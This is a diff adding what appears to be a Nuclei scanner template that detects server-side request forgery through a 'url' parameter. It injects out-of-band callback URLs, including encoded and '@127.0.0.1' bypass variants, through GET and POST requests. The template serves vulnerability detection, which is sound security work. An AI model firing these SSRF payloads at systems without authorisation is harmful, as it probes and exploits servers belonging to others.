@@ -1,0 +1,71 @@
+id: ssrf-url-parameter
+
+info:
+  name: SSRF Detection via URL Parameter
+  author: pdteam
+  severity: high
+  description: |
+    Detects Server-Side Request Forgery (SSRF) via a url query string parameter (GET)
+    and a url form body parameter (POST).
+    The template injects an interactsh out-of-band URL into the parameter and confirms
+    exploitation by detecting an inbound DNS or HTTP callback from the target server.
+    SSRF in a url parameter is typically caused by the application fetching a
+    user-supplied address server-side (webhooks, URL previews, PDF renderers, proxies, etc.).
+  reference:
+    - https://owasp.org/www-community/attacks/Server_Side_Request_Forgery
+    - https://portswigger.net/web-security/ssrf
+  tags: ssrf,oast,interactsh,owasp,injection
+
+http:
+  # ── GET: url parameter in the query string ─────────────────────────────────
+  # Covers endpoints such as:
+  #   /fetch?url=<target>
+  #   /proxy?url=<target>
+  #   /preview?url=<target>
+  #   /webhook?url=<target>
+  - method: GET
+    path:
+      - "{{BaseURL}}?url=http://{{interactsh-url}}"
+      - "{{BaseURL}}?url=https://{{interactsh-url}}"
+      - "{{BaseURL}}?url=http://{{interactsh-url}}/"
+      - "{{BaseURL}}?url=http://{{interactsh-url}}%2F"
+      - "{{BaseURL}}?url=%68%74%74%70%3A%2F%2F{{interactsh-url}}"
+      - "{{BaseURL}}?url=http://{{interactsh-url}}@127.0.0.1"
+    stop-at-first-match: true
+    matchers-condition: or
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "dns"
+          - "http"
+
+      # Secondary confirmation: some apps echo the fetched URL or hostname back
+      - type: word
+        part: interactsh_request
+        words:
+          - "GET /"
+          - "Host:"
+
+  # ── POST: url parameter in an application/x-www-form-urlencoded body ───────
+  # Covers endpoints that accept the callback/target URL as a POST field, e.g.:
+  #   curl -d 'url=<target>' https://target/webhook
+  - method: POST
+    path:
+      - "{{BaseURL}}"
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "url=http://{{interactsh-url}}"
+    matchers-condition: or
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "dns"
+          - "http"
+
+      - type: word
+        part: interactsh_request
+        words:
+          - "GET /"
+          - "Host:"
